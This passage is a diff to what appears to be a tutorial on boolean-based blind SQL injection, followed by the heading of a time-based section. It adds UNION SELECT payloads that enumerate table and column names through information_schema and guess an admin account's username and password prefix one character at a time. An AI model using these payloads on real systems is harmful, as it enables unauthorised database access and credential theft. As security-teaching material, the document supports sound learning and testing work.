@@ -135,7 +135,10 @@ admin123' UNION SELECT 1,2,3 WHERE database() LIKE 'a%';--
 False? Not 'a'. Try b%, c%, keep going. When the response flips to true, you have found the first letter. Then move to the second character: sa%, sb%, sc%, etc. and keep narrowing until you have the full name.
 
 Step 3: Get table and column names. Same technique against information_schema:
-admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'db_name' AND table_name LIKE 'a%';--
+admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'db_name' AND table_name LIKE 'u%';--
+admin123' UNION SELECT 1,2,3 FROM information_schema.columns WHERE table_name = 'table_name' AND column_name LIKE 'userna%';--
+admin123' UNION SELECT 1,2,3 FROM table_name WHERE column_name like 'admi%'
+admin123' UNION SELECT 1,2,3 FROM table_name WHERE column1 = 'admin' AND column2 like 'ieatpizz%'
 
 Time-Based Blind SQL Injection
 Time-Based Blind SQLi is for when the application gives you absolutely nothing to work with visually
